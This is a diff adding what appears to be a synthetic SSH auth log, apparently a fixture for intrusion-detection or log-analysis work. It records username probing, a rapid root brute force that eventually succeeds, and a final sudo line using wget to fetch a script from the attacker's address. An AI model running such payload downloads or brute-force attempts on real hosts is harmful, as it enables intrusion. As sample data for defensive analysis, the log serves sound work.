@@ -1,0 +1,78 @@
+Dec 11 03:05:00 kali-srv sshd[2006]: Accepted publickey for alex from 10.0.0.5 port 50122 ssh2: ED25519 SHA256:Zk3fXq1pM0bTq9cYvW7nH2sLr8uA4eJ6dG5iO0pK1aQ
+Dec 11 03:05:01 kali-srv sshd[2009]: pam_unix(sshd:session): session opened for user alex(uid=1000) by (uid=0)
+Dec 11 03:07:00 kali-srv CRON[2016]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+Dec 11 03:12:00 kali-srv sshd[2017]: Invalid user admin from 192.0.2.44 port 40000
+Dec 11 03:12:02 kali-srv sshd[2019]: Failed password for invalid user admin from 192.0.2.44 port 40000 ssh2
+Dec 11 03:19:00 kali-srv sshd[2028]: Invalid user test from 192.0.2.44 port 40001
+Dec 11 03:19:02 kali-srv sshd[2030]: Failed password for invalid user test from 192.0.2.44 port 40001 ssh2
+Dec 11 03:20:29 kali-srv sshd[2046]: Invalid user admin from 198.51.100.23 port 51000
+Dec 11 03:20:30 kali-srv sshd[2050]: Failed password for invalid user admin from 198.51.100.23 port 51000 ssh2
+Dec 11 03:22:01 kali-srv sshd[2052]: Invalid user ubuntu from 198.51.100.23 port 51001
+Dec 11 03:22:02 kali-srv sshd[2059]: Failed password for invalid user ubuntu from 198.51.100.23 port 51001 ssh2
+Dec 11 03:24:13 kali-srv sshd[2061]: Invalid user deploy from 198.51.100.23 port 51002
+Dec 11 03:24:14 kali-srv sshd[2065]: Failed password for invalid user deploy from 198.51.100.23 port 51002 ssh2
+Dec 11 03:26:00 kali-srv sshd[2036]: Invalid user oracle from 192.0.2.44 port 40002
+Dec 11 03:26:02 kali-srv sshd[2037]: Failed password for invalid user oracle from 192.0.2.44 port 40002 ssh2
+Dec 11 03:26:02 kali-srv sshd[2074]: Invalid user git from 198.51.100.23 port 51003
+Dec 11 03:26:03 kali-srv sshd[2081]: Failed password for invalid user git from 198.51.100.23 port 51003 ssh2
+Dec 11 03:28:01 kali-srv sshd[2083]: Invalid user postgres from 198.51.100.23 port 51004
+Dec 11 03:28:02 kali-srv sshd[2087]: Failed password for invalid user postgres from 198.51.100.23 port 51004 ssh2
+Dec 11 03:30:20 kali-srv sshd[2088]: Invalid user ftpuser from 198.51.100.23 port 51005
+Dec 11 03:30:21 kali-srv sshd[2095]: Failed password for invalid user ftpuser from 198.51.100.23 port 51005 ssh2
+Dec 11 03:32:01 kali-srv sshd[2099]: Invalid user support from 198.51.100.23 port 51006
+Dec 11 03:32:02 kali-srv sshd[2100]: Failed password for invalid user support from 198.51.100.23 port 51006 ssh2
+Dec 11 03:34:17 kali-srv sshd[2103]: Failed password for backup from 198.51.100.23 port 51007 ssh2
+Dec 11 03:36:09 kali-srv sshd[2110]: Invalid user jenkins from 198.51.100.23 port 51008
+Dec 11 03:36:10 kali-srv sshd[2113]: Failed password for invalid user jenkins from 198.51.100.23 port 51008 ssh2
+Dec 11 03:38:17 kali-srv sshd[2115]: Invalid user pi from 198.51.100.23 port 51009
+Dec 11 03:38:18 kali-srv sshd[2120]: Failed password for invalid user pi from 198.51.100.23 port 51009 ssh2
+Dec 11 03:40:17 kali-srv sshd[2123]: Invalid user guest from 198.51.100.23 port 51010
+Dec 11 03:40:18 kali-srv sshd[2125]: Failed password for invalid user guest from 198.51.100.23 port 51010 ssh2
+Dec 11 03:42:18 kali-srv sshd[2129]: Failed password for www-data from 198.51.100.23 port 51011 ssh2
+Dec 11 03:55:01 kali-srv sshd[2131]: Failed password for root from 203.0.113.50 port 33000 ssh2
+Dec 11 03:55:06 kali-srv sshd[2133]: Failed password for root from 203.0.113.50 port 33001 ssh2
+Dec 11 03:55:10 kali-srv sshd[2134]: Failed password for root from 203.0.113.50 port 33002 ssh2
+Dec 11 03:55:14 kali-srv sshd[2138]: Failed password for root from 203.0.113.50 port 33003 ssh2
+Dec 11 03:55:17 kali-srv sshd[2147]: Failed password for root from 203.0.113.50 port 33004 ssh2
+Dec 11 03:55:21 kali-srv sshd[2153]: Failed password for root from 203.0.113.50 port 33005 ssh2
+Dec 11 03:55:22 kali-srv sshd[2161]: Disconnecting authenticating user root 203.0.113.50 port 33005: Too many authentication failures [preauth]
+Dec 11 03:55:26 kali-srv sshd[2169]: Failed password for root from 203.0.113.50 port 33006 ssh2
+Dec 11 03:55:29 kali-srv sshd[2174]: Failed password for root from 203.0.113.50 port 33007 ssh2
+Dec 11 03:55:32 kali-srv sshd[2177]: Failed password for root from 203.0.113.50 port 33008 ssh2
+Dec 11 03:55:38 kali-srv sshd[2181]: Failed password for root from 203.0.113.50 port 33009 ssh2
+Dec 11 03:55:40 kali-srv sshd[2186]: Failed password for root from 203.0.113.50 port 33010 ssh2
+Dec 11 03:55:46 kali-srv sshd[2194]: Failed password for root from 203.0.113.50 port 33011 ssh2
+Dec 11 03:55:47 kali-srv sshd[2200]: Disconnecting authenticating user root 203.0.113.50 port 33011: Too many authentication failures [preauth]
+Dec 11 03:55:50 kali-srv sshd[2208]: Failed password for root from 203.0.113.50 port 33012 ssh2
+Dec 11 03:55:53 kali-srv sshd[2210]: Failed password for root from 203.0.113.50 port 33013 ssh2
+Dec 11 03:55:56 kali-srv sshd[2219]: Failed password for root from 203.0.113.50 port 33014 ssh2
+Dec 11 03:56:01 kali-srv sshd[2222]: Failed password for root from 203.0.113.50 port 33015 ssh2
+Dec 11 03:56:05 kali-srv sshd[2225]: Failed password for root from 203.0.113.50 port 33016 ssh2
+Dec 11 03:56:09 kali-srv sshd[2232]: Failed password for root from 203.0.113.50 port 33017 ssh2
+Dec 11 03:56:10 kali-srv sshd[2233]: Disconnecting authenticating user root 203.0.113.50 port 33017: Too many authentication failures [preauth]
+Dec 11 03:56:14 kali-srv sshd[2235]: Failed password for root from 203.0.113.50 port 33018 ssh2
+Dec 11 03:56:18 kali-srv sshd[2241]: Failed password for root from 203.0.113.50 port 33019 ssh2
+Dec 11 03:56:21 kali-srv sshd[2247]: Failed password for root from 203.0.113.50 port 33020 ssh2
+Dec 11 03:56:26 kali-srv sshd[2255]: Failed password for root from 203.0.113.50 port 33021 ssh2
+Dec 11 03:56:30 kali-srv sshd[2263]: Failed password for root from 203.0.113.50 port 33022 ssh2
+Dec 11 03:56:32 kali-srv sshd[2265]: Failed password for root from 203.0.113.50 port 33023 ssh2
+Dec 11 03:56:33 kali-srv sshd[2270]: Disconnecting authenticating user root 203.0.113.50 port 33023: Too many authentication failures [preauth]
+Dec 11 03:56:37 kali-srv sshd[2272]: Failed password for root from 203.0.113.50 port 33024 ssh2
+Dec 11 03:56:40 kali-srv sshd[2277]: Failed password for root from 203.0.113.50 port 33025 ssh2
+Dec 11 03:56:46 kali-srv sshd[2285]: Failed password for root from 203.0.113.50 port 33026 ssh2
+Dec 11 03:56:49 kali-srv sshd[2292]: Failed password for root from 203.0.113.50 port 33027 ssh2
+Dec 11 03:56:54 kali-srv sshd[2298]: Failed password for root from 203.0.113.50 port 33028 ssh2
+Dec 11 03:56:56 kali-srv sshd[2306]: Failed password for root from 203.0.113.50 port 33029 ssh2
+Dec 11 03:56:57 kali-srv sshd[2312]: Disconnecting authenticating user root 203.0.113.50 port 33029: Too many authentication failures [preauth]
+Dec 11 03:57:00 kali-srv sshd[2314]: Failed password for root from 203.0.113.50 port 33030 ssh2
+Dec 11 03:57:05 kali-srv sshd[2315]: Failed password for root from 203.0.113.50 port 33031 ssh2
+Dec 11 03:57:08 kali-srv sshd[2320]: Failed password for root from 203.0.113.50 port 33032 ssh2
+Dec 11 03:57:12 kali-srv sshd[2324]: Failed password for root from 203.0.113.50 port 33033 ssh2
+Dec 11 03:57:17 kali-srv sshd[2331]: Failed password for root from 203.0.113.50 port 33034 ssh2
+Dec 11 03:57:21 kali-srv sshd[2333]: Failed password for root from 203.0.113.50 port 33035 ssh2
+Dec 11 03:57:22 kali-srv sshd[2336]: Disconnecting authenticating user root 203.0.113.50 port 33035: Too many authentication failures [preauth]
+Dec 11 03:57:25 kali-srv sshd[2343]: Failed password for root from 203.0.113.50 port 33036 ssh2
+Dec 11 03:57:30 kali-srv sshd[2348]: Failed password for root from 203.0.113.50 port 33037 ssh2
+Dec 11 03:57:35 kali-srv sshd[2351]: Accepted password for root from 203.0.113.50 port 33099 ssh2
+Dec 11 03:57:36 kali-srv sshd[2358]: pam_unix(sshd:session): session opened for user root(uid=0) by (uid=0)
+Dec 11 03:58:35 kali-srv sudo[2367]: root : TTY=pts/1 ; PWD=/root ; USER=root ; COMMAND=/usr/bin/wget http://203.0.113.50/x.sh
